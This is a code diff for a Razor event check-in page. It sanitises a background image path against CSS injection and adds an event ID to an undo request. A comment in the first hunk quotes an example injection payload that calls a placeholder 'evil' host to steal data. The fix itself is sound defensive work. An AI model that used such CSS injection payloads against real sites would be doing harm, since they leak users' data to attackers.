@@ -51,13 +51,18 @@
         var bgUrl = ViewBag.BackgroundImageUrl as string;
         var stats = Model.Stats;
         var pct = stats.TotalGuests > 0 ? (int)Math.Round((double)stats.CheckedInGuests / stats.TotalGuests * 100) : 0;
+        // Sanitize for CSS context: allow only conservative chars typical of upload paths
+        // (alnum, dash, underscore, slash, dot). Razor @ encodes for HTML, NOT CSS — a
+        // saved filename containing ' or ) would close the url() and inject CSS rules
+        // (background:url(https://evil/?steal=…)).
+        var bgUrlSafe = !string.IsNullOrEmpty(bgUrl) && System.Text.RegularExpressions.Regex.IsMatch(bgUrl, @"^[A-Za-z0-9_./-]+$") ? bgUrl : null;
 
         <!-- Full-page background -->
-        @if (!string.IsNullOrEmpty(bgUrl))
+        @if (!string.IsNullOrEmpty(bgUrlSafe))
         {
             <style>
                 main {
-                    background: url('/@bgUrl') center/cover fixed no-repeat;
+                    background: url('/@bgUrlSafe') center/cover fixed no-repeat;
                     position: relative;
                 }
                 main::before {
@@ -348,7 +353,7 @@
                     const res = await fetch('/api/checkin/undo', {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json', ...(csrfToken ? { 'RequestVerificationToken': csrfToken } : {}) },
-                        body: JSON.stringify({ guestId })
+                        body: JSON.stringify({ eventId, guestId })
                     });
                     const json = await res.json();
                     if (json.success) {
